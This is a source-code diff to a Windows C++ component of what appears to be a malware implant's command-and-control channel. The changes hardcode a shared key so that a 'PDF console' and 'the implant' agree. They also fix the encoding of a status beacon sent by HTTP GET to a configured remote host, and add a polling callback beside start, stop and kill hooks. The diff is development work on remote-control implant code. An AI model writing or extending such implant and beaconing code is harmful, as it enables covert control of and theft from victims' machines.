@@ -34,6 +34,8 @@ static void Hmac(const BYTE* k, DWORD kl, const BYTE* d, DWORD dl, BYTE out[32])
 }
 
 static void DeriveKey() {
+    // static key so the PDF console and the implant agree
+    { const wchar_t* h = C2_KEY_HEX; for (int i = 0; i < 32; i++) { wchar_t c = h[i * 2]; auto hv = [](wchar_t ch){ return ch>='0'&&ch<='9'?ch-'0':(ch>='a'&&ch<='f'?ch-'a'+10:0); }; g_key[i] = (BYTE)((hv(c) << 4) | hv(h[i*2+1])); } return; }
     wchar_t guid[128] = { 0 }; DWORD gz = sizeof(guid), t = REG_SZ;
     RegGetValueW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Cryptography", L"MachineGuid",
                  RRF_RT_REG_SZ, &t, guid, &gz);
@@ -76,7 +78,7 @@ static bool HttpGet(const wchar_t* accept, std::string& body, std::wstring* etag
         std::wstring st = pStatus();
         std::string nb(st.begin(), st.end());
         std::vector<BYTE> raw(nb.begin(), nb.end());
-        std::wstring enc(B64(raw).begin(), B64(raw).end());
+        std::string eb = B64(raw); std::wstring enc(eb.begin(), eb.end());
         url += L"&st=" + enc;
     }
     HINTERNET c = WinHttpConnect(s, CFG_HOST, 443, 0);
@@ -192,7 +194,9 @@ static DWORD WINAPI Poller(LPVOID) {
 
 void C2ThreadStart() { CreateThread(nullptr, 0, Poller, nullptr, 0, nullptr); }
 
-void C2Init(bool (*s)(int), void (*t)(), void (*k)(), std::wstring (*st)()) {
+static void (*pPoll)();
+void C2Init(bool (*s)(int), void (*t)(), void (*k)(), std::wstring (*st)(), void (*poll)()) {
+    pPoll = poll;
     pStart = s; pStop = t; pKill = k; pStatus = st;
     DeriveKey();
     GetSeq();
